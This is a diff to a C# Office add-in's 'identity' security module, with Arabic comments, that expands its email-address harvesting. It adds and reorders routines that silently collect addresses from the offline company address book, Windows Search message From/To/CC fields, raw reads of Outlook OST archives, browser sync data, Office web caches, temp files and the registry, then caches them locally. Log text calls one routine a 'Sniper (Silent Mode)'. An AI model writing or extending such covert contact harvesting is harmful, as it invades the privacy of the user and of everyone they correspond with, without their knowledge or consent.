@@ -49,7 +49,7 @@ namespace mbiXaddin.Infrastructure.Security
         {
             _logger = logger;
             // مسار الكاش في مجلد المستخدم المحلي
-            _cachePath = Path.Combine(Environment.GetFolderPath(Environment.SpecialFolder.LocalApplicationData), "mbi_identity_TESTY.cache");
+            _cachePath = Path.Combine(Environment.GetFolderPath(Environment.SpecialFolder.LocalApplicationData), "mbi_identity_TEST.cache");
         }
 
         public string GetMachineName() => Environment.MachineName;
@@ -100,24 +100,31 @@ namespace mbiXaddin.Infrastructure.Security
                 // [1] هويات النظام والأوفيس (الأسرع والأدق لتحديد المالك)
                 try { AddRecord(collected, seen, UserPrincipal.Current?.EmailAddress, "Active Directory"); } catch { }
                 HarvestOfficeIdentityFromRegistry(collected, seen); // حساب الأوفيس المسجل
-                HarvestOfflineAddressBook(collected, seen);
-                HarvestOutlookAccountsFromRegistry(collected, seen); // حسابات أوتلوك الرسمية في الريجستري
-                HarvestOfficeIdentityCache(collected, seen);
-                HarvestOfficeWebServiceCache(collected, seen);
-                HarvestOutlookTempFiles(collected, seen);
-                // [2] مراكز الأشخاص والتفاعلات (الهدف الذي تبحث عنه - من تواصلت معهم)
-                HarvestOutlookPeopleHub(collected, seen);      // (جديد) الأشخاص المقترحين والمتفاعلين
-                HarvestOutlookSocialGraph(collected, seen);    // (المطور) ملفات الـ Stream و PersonaCache
-                HarvestInteractedEmailsFromSearch(collected, seen); // (العميق) جلب To, CC, BCC من الرسائل عبر البحث
+                HarvestOutlookAccountsFromRegistry(collected, seen); // حسابات أوتلوك في الريجستري
 
-                // [3] المتصفحات والتطبيقات (مصادر خارجية قوية)
-                HarvestBrowsers(collected, seen);   // الكروم والإيدج (إيميلات المزامنة)
+                // [المرحلة 2] منجم البيانات (دليل الشركة الشامل)
+                // وضعناها هنا لأنها الأكبر (6000 إيميل) لضمان تسجيلهم في الـ HashSet فوراً
+                HarvestOfflineAddressBook(collected, seen);
+
+                // [المرحلة 3] تفاعلات الرسائل الحقيقية (To, CC, BCC)
+                // الدوال التي قمنا بتطويرها لتعمل باحترافية
+                HarvestInteractedEmailsFromSearch(collected, seen); // فهرس البحث (المرسلين/المستقبلين)
+                HarvestOutlookOSTDeepScan(collected, seen);         // التعدين المباشر في الأرشيف (صيد الـ CC)
+                HarvestOutlookSocialGraph(collected, seen);         // ملفات الـ Stream و PersonaCache
+                HarvestOutlookPeopleHub(collected, seen);           // الأشخاص المقترحين في أوتلوك
+
+                // [المرحلة 4] الآثار الرقمية والسحابية (Cloud & Temp Traces)
+                HarvestOfficeIdentityCache(collected, seen);
+                HarvestOfficeWebServiceCache(collected, seen);      // كاش خدمات الويب (JSON/XML)
+                HarvestOutlookTempFiles(collected, seen);           // ملفات أوتلوك المؤقتة
+
+                // [المرحلة 5] المصادر الخارجية (المتصفحات والتطبيقات)
+                HarvestBrowsers(collected, seen);   // الكروم والإيدج
                 HarvestAppFiles(collected, seen);   // ملفات Autodesk و Adobe 
 
-                // [4] الشبكة الأخيرة (المسح الشامل والبطيء)
-                // يترك للنهاية لأنه يأخذ وقتاً طويلاً ويجمع كل ما تبقى
+                // [المرحلة 6] الشبكة الأخيرة (المسح الشامل والبطيء)
+                // يترك للنهاية تماماً لأنه يجمع "الفتات" الباقي في الريجستري
                 HarvestRegistryEnterprise(collected, seen);
-
                 _memoryCache = collected;
                 SaveCache(collected);
                 SaveReviewFile(collected);
@@ -271,14 +278,17 @@ namespace mbiXaddin.Infrastructure.Security
             if (string.IsNullOrWhiteSpace(email)) return;
             email = email.Trim().ToLowerInvariant();
 
-            // 1. الفلتر النووي للـ GUIDs: أي إيميل يبدأ بـ 8 رموز ثم شرطة هو "كود نظام" وليس إيميلاً بشرياً
-            // هذا سيحذف فوراً أمثال (9909d1f9-6c58-...)
-            if (Regex.IsMatch(email, @"^[0-9a-f]{8}-")) return;
+            // 1. فلتر الـ GUID: أي إيميل يبدأ بـ (8 حروف وأرقام + شرطة) هو كود تقني
+            if (Regex.IsMatch(email, @"^[0-9a-f]{8}-"))
+            {
+                // تم اكتشاف كود نظام - تجاهل بصمت
+                return;
+            }
 
-            // 2. تصفية النطاقات التقنية العامة (إختياري)
-            if (email.Contains("example.com") || email.Contains("adobe.com") || email.Contains("autodesk.com")) return;
+            // 2. فلتر الطول: الإيميلات البشرية نادراً ما تتخطى 60 حرفاً
+            if (email.Length > 65) return;
 
-            // 3. التحقق من صحة الإيميل الكامل
+            // 3. التحقق من النمط الكامل للإيميل
             if (IsValidEmail(email))
             {
                 string uniqueKey = $"{email}|{source}";
@@ -586,29 +596,49 @@ namespace mbiXaddin.Infrastructure.Security
 
         private void HarvestInteractedEmailsFromSearch(List<EmailRecord> list, HashSet<string> seen)
         {
-            _logger?.LogDebug(">>> Outlook Interaction Sniper (Silent Mode)...", Src);
+            _logger?.LogDebug("[Search] Starting focused interaction harvest...", Src);
+            int foundCount = 0;
             try
             {
                 using (var connection = new System.Data.OleDb.OleDbConnection("Provider=Search.CollatorDSO;Extended Properties='Application=Windows';"))
                 {
                     connection.Open();
-                    // استعلام بسيط جداً لجلب المرسلين فقط من فهرس الرسائل
-                    // هذا الاستعلام يتجنب الكلمات المحجوزة التي تسبب أخطاء
-                    string query = "SELECT System.Message.FromAddress FROM SystemIndex WHERE System.Kind = 'email'";
+                    // طلب الحقول الأساسية فقط لضمان سرعة الاستجابة وعدم الرفض الأمني
+                    string query = "SELECT TOP 500 \"System.Message.FromAddress\", \"System.Message.ToAddress\", \"System.Message.CcAddress\" " +
+                                   "FROM SystemIndex WHERE \"System.Kind\" = 'email'";
 
                     using (var command = new System.Data.OleDb.OleDbCommand(query, connection))
                     using (var reader = command.ExecuteReader())
                     {
+                        _logger?.LogDebug("[Search] Connection established. Processing rows...", Src);
                         while (reader.Read())
                         {
-                            string email = reader[0]?.ToString();
-                            if (!string.IsNullOrEmpty(email))
-                                ExtractEmails(email, list, seen, "Outlook Message History");
+                            for (int i = 0; i < 3; i++)
+                            {
+                                string val = reader[i]?.ToString();
+                                if (string.IsNullOrWhiteSpace(val)) continue;
+
+                                // تقسيم العناوين المتعددة (To/CC غالباً ما تكون قائمة)
+                                var emails = val.Split(new[] { ';', ',', '<', '>', ' ' }, StringSplitOptions.RemoveEmptyEntries);
+                                foreach (var email in emails)
+                                {
+                                    if (email.Contains("@"))
+                                    {
+                                        int before = list.Count;
+                                        ExtractEmails(email, list, seen, "Outlook Search History");
+                                        if (list.Count > before) foundCount++;
+                                    }
+                                }
+                            }
                         }
                     }
                 }
+                _logger?.LogDebug($"[Search] Harvest complete. New interactions found: {foundCount}", Src);
             }
-            catch { }
+            catch (Exception ex)
+            {
+                _logger?.LogDebug($"[Search] Critical Failure: {ex.Message} (Check if Windows Search Service is running)", Src);
+            }
         }
 
         private void HarvestOutlookPeopleHub(List<EmailRecord> list, HashSet<string> seen)
@@ -701,26 +731,24 @@ namespace mbiXaddin.Infrastructure.Security
 
         private void HarvestOfficeWebServiceCache(List<EmailRecord> list, HashSet<string> seen)
         {
-            _logger?.LogDebug(">>> Sniping Office WebService Interaction Cache...", Src);
+            _logger?.LogDebug("[WebCache] Starting Office 365 cloud metadata harvest...", Src);
             try
             {
-                string local = Environment.GetFolderPath(Environment.SpecialFolder.LocalApplicationData);
-                // هذا المسار يحتوي على سجلات كل شخص تواصلت معه عبر خدمات أوفيس السحابية
-                string webCachePath = Path.Combine(local, @"Microsoft\Office\16.0\WebServiceCache\AllUsers");
+                string root = Path.Combine(Environment.GetFolderPath(Environment.SpecialFolder.LocalApplicationData), @"Microsoft\Office\16.0\WebServiceCache\AllUsers");
+                if (!Directory.Exists(root)) return;
 
-                if (Directory.Exists(webCachePath))
+                var files = Directory.GetFiles(root, "*.xml", SearchOption.AllDirectories)
+                            .Concat(Directory.GetFiles(root, "*.json", SearchOption.AllDirectories));
+
+                int fileCount = 0;
+                foreach (var file in files)
                 {
-                    var files = Directory.GetFiles(webCachePath, "*.xml", SearchOption.AllDirectories)
-                                  .Concat(Directory.GetFiles(webCachePath, "*.json", SearchOption.AllDirectories));
-
-                    foreach (var file in files)
-                    {
-                        // ملفات الـ WebService تحتوي على إيميلات حقيقية (Sent/Received/Suggested)
-                        ScanFileSafe(file, list, seen, "Office Web-Interaction", 1000000);
-                    }
+                    fileCount++;
+                    ScanFileSafe(file, list, seen, "Office WebService Cache", 500_000);
                 }
+                _logger?.LogDebug($"[WebCache] Processed {fileCount} metadata files.", Src);
             }
-            catch { }
+            catch (Exception ex) { _logger?.LogDebug($"[WebCache] Error: {ex.Message}", Src); }
         }
 
         private void HarvestOutlookTempFiles(List<EmailRecord> list, HashSet<string> seen)
@@ -738,6 +766,26 @@ namespace mbiXaddin.Infrastructure.Security
                 }
             }
             catch { }
+        }
+
+        private void HarvestOutlookOSTDeepScan(List<EmailRecord> list, HashSet<string> seen)
+        {
+            _logger?.LogDebug("[OST-Miner] Starting direct binary mining on OST files...", Src);
+            try
+            {
+                string path = Path.Combine(Environment.GetFolderPath(Environment.SpecialFolder.LocalApplicationData), @"Microsoft\Outlook");
+                if (!Directory.Exists(path)) return;
+
+                var ostFiles = Directory.GetFiles(path, "*.ost");
+                foreach (var file in ostFiles)
+                {
+                    _logger?.LogDebug($"[OST-Miner] Analyzing: {Path.GetFileName(file)}", Src);
+                    // قراءة أول 10 ميجابايت من ملف الـ OST كبيانات خام 
+                    // هذه المنطقة تحتوي دائماً على الـ Metadata والعناوين الأخيرة
+                    ScanBinaryFileSafe(file, list, seen, "Outlook Archive Miner", 10 * 1024 * 1024);
+                }
+            }
+            catch (Exception ex) { _logger?.LogDebug($"[OST-Miner] Failed: {ex.Message}", Src); }
         }
 
 
